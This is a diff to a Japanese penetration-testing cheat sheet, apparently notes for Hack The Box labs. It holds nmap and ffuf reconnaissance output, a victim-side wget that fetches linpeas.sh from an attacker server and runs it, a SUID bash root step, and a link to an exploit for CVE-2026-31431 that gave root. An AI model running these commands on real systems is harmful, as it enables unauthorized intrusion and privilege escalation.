@@ -7,7 +7,7 @@
 nmap  -Pn -p- --min-rate 5000 -oN nmapAll.txt xxx.htb  
 
 # その後、ポート指定して、スクリプト検索
-nmap -sV -sC -Pn -p- --min-rate 5000 -oN nmapSelected.txt xxx.htb 
+nmap -sV -sC -p 22,80,443 --min-rate 500 -oN nmapSelected.txt xxx.htb 
 
 UDP
 $ sudo nmap -sU -top-ports 20 -oN nmapUDP.txt xxx.htb
@@ -36,6 +36,34 @@ ID           Response   Lines    Word       Chars       Payload
 
 000000019:   401        14 L     54 W       463 Ch      "dev - dev"    
 000000061:   200        5 L      9 W        108 Ch      "stats - stats" 
+
+┌──(kali㉿kali)-[~/htb/kobold]
+└─$ ffuf -w /home/kali/SecLists/Discovery/DNS/subdomains-top1million-110000.txt  -u "https://kobold.htb" -H "HOST:FUZZ.kobold.htb" -fc 302
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : https://kobold.htb
+ :: Wordlist         : FUZZ: /home/kali/SecLists/Discovery/DNS/subdomains-top1million-110000.txt
+ :: Header           : Host: FUZZ.kobold.htb
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 302
+________________________________________________
+
+bin                     [Status: 200, Size: 24402, Words: 1218, Lines: 386, Duration: 366ms]
+mcp                     [Status: 200, Size: 466, Words: 57, Lines: 15, Duration: 336ms]
 ```
 
 ## Access
@@ -197,16 +225,10 @@ kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpul
 
 kali $ python3 -m http.server 8000
 
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
-```
-
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
+victim$ wget http://10.10.14.3:8000/linpeas.sh
+victim$ chmod +x linpeas.sh
+./linpeas.sh -a > linpeas.txt
+less -r linpeas.txt
 ```
 
 ### WinPEAS
@@ -233,3 +255,7 @@ chmod u+s /usr/bin/bash
 sau@pc:~$ bash -p
 bash-5.0# 
 ```
+
+### Copy Fail
+
+[CVE-2026-31431](https://github.com/AliHzSec/CVE-2026-31431) ニュースになっていたので使ってみると簡単にrootが取れた。
